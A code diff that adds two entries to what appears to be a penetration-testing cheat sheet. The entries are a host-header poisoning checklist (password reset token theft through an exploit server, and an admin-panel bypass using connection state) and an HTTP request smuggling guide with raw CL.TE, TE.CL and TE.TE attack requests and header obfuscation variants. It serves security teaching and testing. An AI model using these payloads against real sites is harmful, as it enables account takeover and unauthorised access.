@@ -149,6 +149,241 @@ Additionally, check manually:
 
 ##### END CHECKS`
             },
+            {
+                title: "'Host-Header poisoning' attack",
+                explanation: "Use 'Host-Header poisoning' to manipulate the Host header in HTTP requests, which can lead to various attacks such as cache poisoning, password reset poisoning, and more",
+                language: "language-markdown",
+                command: "Host-Header poisoning # checks",
+                command_variation: `##### REFERENCE:
+https://portswigger.net/web-security/host-header
+ 
+##### DESCRIPTION:
+Host header attacks occur when an application uses the Host header from an HTTP request in an unsafe way, allowing an attacker to manipulate it for malicious purposes.
+ 
+##### START CHECKS
+Host Header Attacks Checklist
+ 
+## A. Password Reset Poisoning
+ 
+- [ ] Navigate to "Forgot password" and submit a reset for your own account (e.g. : \`tmp_username\`).
+- [ ] Intercept the \`POST /forgot-password\` request in Burp.
+- [ ] Add the header \`HEADER_X : <exploit-server>\` and resend the request for \`tmp_username\`.
+- [ ] Confirm in the logs (collaborator) that the reset link now contains the password reset token.
+- [ ] Repeat the request with \`username=carlos\` (keeping \`HEADER_X\` pointed at your exploit server).
+- [ ] Check the **Access Log** on the exploit server for an incoming \`GET\` request containing a reset token.
+- [ ] Use the token to reset the user his password and log in.
+ 
+## B. Host Validation Bypass via Connection State
+ 
+- [ ] Send a normal \`GET /\` request to the target domain > confirm a \`200 OK\`.
+- [ ] Send a \`GET /admin\` with \`Host: 192.168.0.1\` expect a \`301\` or block (validation kicks in).
+- [ ] Create a **tab group** in Burp Repeater with two requests:
+  - [ ] **Tab 1:** Normal \`GET /\` to the real domain (valid Host header).
+  - [ ] **Tab 2:** \`GET /admin\` with \`Host: 192.168.0.1\`.
+- [ ] Send via **"Send group (single connection)"** -- the front-end only validates the first request and lets the second one through.
+- [ ] Confirm \`200 OK\` on the admin panel and perform the required action (e.g. delete a user).
+
+## Try to update/add the values of 1 of the following headers:
+- \`host\`
+- \`X-Forwarded-Host\`
+- \`X-Forwarded-For\`
+- \`X-Host\`
+- \`X-Forwarded-Server\`
+ 
+## important to note:
+ 
+Connection state attacks exploit the fact that a reverse proxy/front-end only validates the **first request** on a TCP connection.
+ 
+##### END CHECKS`
+},
+            {
+                title: "'HTTP request smuggling' attack",
+                explanation: "HTTP request smuggling is a technique for interfering with the way a web site processes sequences of HTTP requests that are received from one or more users.",
+                language: "language-markdown",
+                command: "HTTP request smuggling # checks, http/ 1.1",
+                command_variation: `##### REFERENCE:
+https://portswigger.net/web-security/request-smuggling#what-is-http-request-smuggling
+ 
+##### DESCRIPTION:
+HTTP request smuggling is a technique for interfering with the way a web site processes sequences of HTTP requests that are received from one or more users. The Front-end request
+should always be complete, whereas the back-end request can be smuggled (incomplete).
+
+##### Type of attacks:
+- \`CL.TE\`: the front-end server uses the Content-Length header and the back-end server uses the Transfer-Encoding header.
+- \`TE.CL\`: the front-end server uses the Transfer-Encoding header and the back-end server uses the Content-Length header.
+- \`TE.TE\`: the front-end and back-end servers both support the Transfer-Encoding header, but one of the servers can be induced not to process it by obfuscating the header in some way. 
+
+- Ensure that you are using http/1.1 in your request (update within burp)
+- ensure that the "Update Content-Length" option is unchecked (update within burp)
+
+##### -  1. START identifying HTTP request smuggling vulnerabilities
+**A. Finding CL.TE vulnerabilities:**
+_What is happening here?_
+The front-end server will process the request body as being 4 bytes long (up to the end of the line containing A), but the back-end server will process the request body as using chunked encoding, and so will wait for the next chunk after processing the first chunk of length 1, which is not sent until after a delay of 10 seconds.
+
+_In short_
+If an application is vulnerable to the CL.TE variant of request smuggling, then sending a request like the following will often cause a time delay:
+
+\`\`\`
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Transfer-Encoding: chunked
+Content-Length: 4
+
+1\\r\\n
+A\\r\\n
+X
+\`\`\`
+**B. Finding TE.CL vulnerabilities:**
+_What is happening here?_
+Since the front-end server uses the Transfer-Encoding header, it will forward only part of this request, omitting the X. The back-end server uses the Content-Length header, expects more content in the message body, and waits for the remaining content to arrive. This will cause an observable time delay. 
+
+_In short_
+If an application is vulnerable to the TE.CL variant of request smuggling, then sending a request like the following will often cause a time delay:
+
+\`\`\`
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Transfer-Encoding: chunked
+Content-Length: 6
+
+0
+
+X
+\`\`\`
+
+##### - END identifying HTTP request smuggling vulnerabilities
+
+##### -  2. START CONFIRMING HTTP request smuggling vulnerabilities
+
+**A. Confirming CL.TE vulnerabilities**
+In order to confirm a CL.TE vulnerability, you would send an attack request like this:
+
+\`\`\`
+POST /search HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 49
+Transfer-Encoding: chunked
+
+e
+q=smuggling&x=
+0
+
+GET /404 HTTP/1.1
+Foo: x
+\`\`\`
+
+If the attack is succesfull, this will cause the subsequent "normal" request to look like this:
+
+\`\`\`
+GET /404 HTTP/1.1
+Foo: xPOST /search HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 11
+
+q=smuggling
+\`\`\`
+Since this request now contains an invalid URL, the server will respond with status code 404, indicating that the attack request did indeed interfere with it. 
+
+**B. Confirming TE.CL vulnerabilities**
+In order to confirm a TE.CL vulnerability, you would send an attack request like this:
+
+\`\`\`
+POST /search HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+
+7c
+GET /404 HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 144
+
+x=
+0
+\`\`\`
+
+If the attack is succesfull, this will cause the subsequent "normal" request to look like this:
+\`\`\`
+GET /404 HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 146
+
+x=
+0
+
+POST /search HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 11
+
+q=smuggling
+\`\`\`
+
+##### - END CONFIRMING HTTP request smuggling vulnerabilities
+
+##### - 3. START EXAMPLES
+
+**A. CL.TE attack:**
+The front-end server processes the Content-Length header and determines that the request body is 13 bytes long, up to the end of SMUGGLED. This request is forwarded on to the back-end server.
+
+The back-end server processes the Transfer-Encoding header, and so treats the message body as using chunked encoding. It processes the first chunk, which is stated to be zero length, and so is treated as terminating the request. The following bytes, SMUGGLED, are left unprocessed, and the back-end server will treat these as being the start of the next request in the sequence. 
+\`\`\` 
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 13
+Transfer-Encoding: chunked
+
+0\\r\\n
+
+SMUGGLED\\r\\n
+\`\`\`
+
+**B. TE.CL attack:**
+The front-end server processes the Transfer-Encoding header, and so treats the message body as using chunked encoding. It processes the first chunk, which is stated to be 8 bytes long, up to the start of the line following SMUGGLED. It processes the second chunk, which is stated to be zero length, and so is treated as terminating the request. This request is forwarded on to the back-end server.
+
+The back-end server processes the Content-Length header and determines that the request body is 3 bytes long, up to the start of the line following 8. The following bytes, starting with SMUGGLED, are left unprocessed, and the back-end server will treat these as being the start of the next request in the sequence. 
+\`\`\`
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Content-Length: 3
+Transfer-Encoding: chunked
+
+8
+SMUGGLED
+0
+\`\`\`
+
+**C. TE.TE behavior: obfuscating the TE header:**
+Here, the front-end and back-end servers both support the Transfer-Encoding header, but one of the servers can be induced not to process it by obfuscating the header in some way.
+
+There are potentially endless ways to obfuscate the Transfer-Encoding header. For example:
+
+\`\`\`
+Transfer-Encoding: xchunked
+
+Transfer-Encoding : chunked
+
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+
+Transfer-Encoding:[tab]chunked
+
+[space]Transfer-Encoding: chunked
+
+X: X[\\n]Transfer-Encoding: chunked
+
+Transfer-Encoding
+: chunked
+\`\`\` 
+
+##### - END EXAMPLES`
+},
             // {
             //     title: "'<...>' attack",
             //     explanation: "Use '' to ...",
